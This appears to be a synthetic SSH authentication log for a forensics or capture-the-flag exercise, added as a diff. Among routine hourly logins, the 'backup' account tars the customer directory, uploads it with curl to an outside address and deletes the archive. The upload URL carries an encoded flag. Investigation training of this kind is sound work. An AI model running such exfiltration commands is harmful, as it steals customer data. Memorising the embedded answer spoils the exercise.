@@ -1,0 +1,52 @@
+Jun 12 00:00:06 fl-nas01 sshd-session[9886]: Accepted publickey for till from 10.30.5.30 port 47749 ssh2: ED25519 SHA256:wdb4//3t9faHRmqsXSCyLsKeMB5GzxZ4A9qAkhHGVZo
+Jun 12 01:00:02 fl-nas01 sshd-session[3708]: Accepted publickey for till from 10.30.5.30 port 45589 ssh2: ED25519 SHA256:wdb4//3t9faHRmqsXSCyLsKeMB5GzxZ4A9qAkhHGVZo
+Jun 12 02:00:03 fl-nas01 sshd-session[1784]: Accepted publickey for till from 10.30.5.30 port 43706 ssh2: ED25519 SHA256:wdb4//3t9faHRmqsXSCyLsKeMB5GzxZ4A9qAkhHGVZo
+Jun 12 03:00:05 fl-nas01 sshd-session[9027]: Accepted publickey for till from 10.30.5.30 port 40950 ssh2: ED25519 SHA256:wdb4//3t9faHRmqsXSCyLsKeMB5GzxZ4A9qAkhHGVZo
+Jun 12 04:00:07 fl-nas01 sshd-session[2491]: Accepted publickey for till from 10.30.5.30 port 46882 ssh2: ED25519 SHA256:wdb4//3t9faHRmqsXSCyLsKeMB5GzxZ4A9qAkhHGVZo
+Jun 12 05:00:07 fl-nas01 sshd-session[3232]: Accepted publickey for till from 10.30.5.30 port 44810 ssh2: ED25519 SHA256:wdb4//3t9faHRmqsXSCyLsKeMB5GzxZ4A9qAkhHGVZo
+Jun 12 06:00:07 fl-nas01 sshd-session[5938]: Accepted publickey for till from 10.30.5.30 port 36632 ssh2: ED25519 SHA256:wdb4//3t9faHRmqsXSCyLsKeMB5GzxZ4A9qAkhHGVZo
+Jun 12 07:00:09 fl-nas01 sshd-session[7794]: Accepted publickey for till from 10.30.5.30 port 46662 ssh2: ED25519 SHA256:wdb4//3t9faHRmqsXSCyLsKeMB5GzxZ4A9qAkhHGVZo
+Jun 12 07:41:58 fl-shop01 sshd-session[6037]: Accepted password for leif from 10.30.1.20 port 42667 ssh2
+Jun 12 08:00:08 fl-nas01 sshd-session[7447]: Accepted publickey for till from 10.30.5.30 port 35976 ssh2: ED25519 SHA256:wdb4//3t9faHRmqsXSCyLsKeMB5GzxZ4A9qAkhHGVZo
+Jun 12 09:00:04 fl-nas01 sshd-session[9273]: Accepted publickey for till from 10.30.5.30 port 50340 ssh2: ED25519 SHA256:wdb4//3t9faHRmqsXSCyLsKeMB5GzxZ4A9qAkhHGVZo
+Jun 12 10:00:07 fl-nas01 sshd-session[3614]: Accepted publickey for till from 10.30.5.30 port 54878 ssh2: ED25519 SHA256:wdb4//3t9faHRmqsXSCyLsKeMB5GzxZ4A9qAkhHGVZo
+Jun 12 10:12:19 fl-shop01 sshd-session[7362]: Accepted password for webadmin from 10.30.9.50 port 48910 ssh2
+Jun 12 10:31:49 fl-shop01 sshd-session[3383]: Accepted password for webadmin from 10.30.9.50 port 45565 ssh2
+Jun 12 11:00:02 fl-nas01 sshd-session[2126]: Accepted publickey for till from 10.30.5.30 port 56443 ssh2: ED25519 SHA256:wdb4//3t9faHRmqsXSCyLsKeMB5GzxZ4A9qAkhHGVZo
+Jun 12 11:04:28 fl-nas01 sshd-session[1861]: Accepted publickey for backup from 10.30.5.10 port 56992 ssh2: ED25519 SHA256:quoMkmeXqyCWKbQzxGkKMXrfgSEopVXxj2i/3mKRfF+
+Jun 12 11:20:01 fl-nas01 sshd-session[3841]: Accepted publickey for backup from 10.30.5.10 port 38531 ssh2: ED25519 SHA256:quoMkmeXqyCWKbQzxGkKMXrfgSEopVXxj2i/3mKRfF+
+Jun 12 11:20:44 fl-nas01 exec: backup: ls /volume1
+Jun 12 12:00:06 fl-nas01 sshd-session[2071]: Accepted publickey for till from 10.30.5.30 port 56776 ssh2: ED25519 SHA256:wdb4//3t9faHRmqsXSCyLsKeMB5GzxZ4A9qAkhHGVZo
+Jun 12 13:00:04 fl-nas01 sshd-session[2795]: Accepted publickey for till from 10.30.5.30 port 47647 ssh2: ED25519 SHA256:wdb4//3t9faHRmqsXSCyLsKeMB5GzxZ4A9qAkhHGVZo
+Jun 12 13:15:29 fl-till01 sshd-session[4383]: Accepted password for webadmin from 10.30.9.50 port 55659 ssh2
+Jun 12 14:00:03 fl-nas01 sshd-session[8954]: Accepted publickey for till from 10.30.5.30 port 50603 ssh2: ED25519 SHA256:wdb4//3t9faHRmqsXSCyLsKeMB5GzxZ4A9qAkhHGVZo
+Jun 12 14:02:45 fl-nas01 sshd-session[3287]: Accepted publickey for backup from 10.30.5.10 port 59903 ssh2: ED25519 SHA256:quoMkmeXqyCWKbQzxGkKMXrfgSEopVXxj2i/3mKRfF+
+Jun 12 14:02:51 fl-nas01 exec: backup: touch /volume1/shop/redteam-was-here.txt
+Jun 12 15:00:02 fl-nas01 sshd-session[1234]: Accepted publickey for till from 10.30.5.30 port 49726 ssh2: ED25519 SHA256:wdb4//3t9faHRmqsXSCyLsKeMB5GzxZ4A9qAkhHGVZo
+Jun 12 15:40:09 fl-nas01 sshd-session[9630]: Accepted publickey for backup from 10.30.5.10 port 52762 ssh2: ED25519 SHA256:quoMkmeXqyCWKbQzxGkKMXrfgSEopVXxj2i/3mKRfF+
+Jun 12 15:40:30 fl-nas01 exec: backup: rm /volume1/shop/redteam-was-here.txt
+Jun 12 15:52:26 fl-shop01 sshd-session[6288]: Accepted password for webadmin from 10.30.9.50 port 58379 ssh2
+Jun 12 16:00:08 fl-nas01 sshd-session[1950]: Accepted publickey for till from 10.30.5.30 port 47008 ssh2: ED25519 SHA256:wdb4//3t9faHRmqsXSCyLsKeMB5GzxZ4A9qAkhHGVZo
+Jun 12 17:00:08 fl-nas01 sshd-session[3695]: Accepted publickey for till from 10.30.5.30 port 45787 ssh2: ED25519 SHA256:wdb4//3t9faHRmqsXSCyLsKeMB5GzxZ4A9qAkhHGVZo
+Jun 12 18:00:03 fl-nas01 sshd-session[9023]: Accepted publickey for till from 10.30.5.30 port 40707 ssh2: ED25519 SHA256:wdb4//3t9faHRmqsXSCyLsKeMB5GzxZ4A9qAkhHGVZo
+Jun 12 18:22:54 fl-nas01 sshd-session[6481]: Accepted password for leif from 10.30.1.20 port 45844 ssh2
+Jun 12 19:00:08 fl-nas01 sshd-session[968]: Accepted publickey for till from 10.30.5.30 port 57192 ssh2: ED25519 SHA256:wdb4//3t9faHRmqsXSCyLsKeMB5GzxZ4A9qAkhHGVZo
+Jun 12 20:00:05 fl-nas01 sshd-session[1335]: Accepted publickey for till from 10.30.5.30 port 56654 ssh2: ED25519 SHA256:wdb4//3t9faHRmqsXSCyLsKeMB5GzxZ4A9qAkhHGVZo
+Jun 12 21:00:04 fl-nas01 sshd-session[3736]: Accepted publickey for till from 10.30.5.30 port 45404 ssh2: ED25519 SHA256:wdb4//3t9faHRmqsXSCyLsKeMB5GzxZ4A9qAkhHGVZo
+Jun 12 22:00:09 fl-nas01 sshd-session[7417]: Accepted publickey for till from 10.30.5.30 port 42207 ssh2: ED25519 SHA256:wdb4//3t9faHRmqsXSCyLsKeMB5GzxZ4A9qAkhHGVZo
+Jun 12 23:00:04 fl-nas01 sshd-session[2222]: Accepted publickey for till from 10.30.5.30 port 57464 ssh2: ED25519 SHA256:wdb4//3t9faHRmqsXSCyLsKeMB5GzxZ4A9qAkhHGVZo
+Jun 13 00:00:08 fl-nas01 sshd-session[7001]: Accepted publickey for till from 10.30.5.30 port 60811 ssh2: ED25519 SHA256:wdb4//3t9faHRmqsXSCyLsKeMB5GzxZ4A9qAkhHGVZo
+Jun 13 01:00:02 fl-nas01 sshd-session[7847]: Accepted publickey for till from 10.30.5.30 port 51925 ssh2: ED25519 SHA256:wdb4//3t9faHRmqsXSCyLsKeMB5GzxZ4A9qAkhHGVZo
+Jun 13 02:00:04 fl-nas01 sshd-session[9312]: Accepted publickey for till from 10.30.5.30 port 60562 ssh2: ED25519 SHA256:wdb4//3t9faHRmqsXSCyLsKeMB5GzxZ4A9qAkhHGVZo
+Jun 13 03:00:02 fl-nas01 sshd-session[6089]: Accepted publickey for till from 10.30.5.30 port 43569 ssh2: ED25519 SHA256:wdb4//3t9faHRmqsXSCyLsKeMB5GzxZ4A9qAkhHGVZo
+Jun 13 03:17:09 fl-nas01 sshd-session[7398]: Accepted publickey for backup from 10.30.5.10 port 57342 ssh2: ED25519 SHA256:quoMkmeXqyCWKbQzxGkKMXrfgSEopVXxj2i/3mKRfF+
+Jun 13 03:17:40 fl-nas01 exec: backup: tar -czf /tmp/.s.tgz /volume1/shop/customers
+Jun 13 03:19:02 fl-nas01 exec: backup: curl -s -T /tmp/.s.tgz http://198.51.100.200/u?id=434f5256414e457b77686f73655f6c6f67696e5f69735f746869737d
+Jun 13 03:19:30 fl-nas01 exec: backup: rm /tmp/.s.tgz
+Jun 13 04:00:04 fl-nas01 sshd-session[9285]: Accepted publickey for till from 10.30.5.30 port 55678 ssh2: ED25519 SHA256:wdb4//3t9faHRmqsXSCyLsKeMB5GzxZ4A9qAkhHGVZo
+Jun 13 05:00:05 fl-nas01 sshd-session[2655]: Accepted publickey for till from 10.30.5.30 port 57730 ssh2: ED25519 SHA256:wdb4//3t9faHRmqsXSCyLsKeMB5GzxZ4A9qAkhHGVZo
+Jun 13 06:00:09 fl-nas01 sshd-session[2286]: Accepted publickey for till from 10.30.5.30 port 45417 ssh2: ED25519 SHA256:wdb4//3t9faHRmqsXSCyLsKeMB5GzxZ4A9qAkhHGVZo
+Jun 13 07:00:05 fl-nas01 sshd-session[2265]: Accepted publickey for till from 10.30.5.30 port 57106 ssh2: ED25519 SHA256:wdb4//3t9faHRmqsXSCyLsKeMB5GzxZ4A9qAkhHGVZo
+Jun 13 08:00:06 fl-nas01 sshd-session[3310]: Accepted publickey for till from 10.30.5.30 port 33617 ssh2: ED25519 SHA256:wdb4//3t9faHRmqsXSCyLsKeMB5GzxZ4A9qAkhHGVZo
+Jun 13 08:05:17 fl-shop01 sshd-session[9195]: Accepted password for leif from 10.30.1.20 port 57414 ssh2
+Jun 13 09:00:05 fl-nas01 sshd-session[3547]: Accepted publickey for till from 10.30.5.30 port 57559 ssh2: ED25519 SHA256:wdb4//3t9faHRmqsXSCyLsKeMB5GzxZ4A9qAkhHGVZo
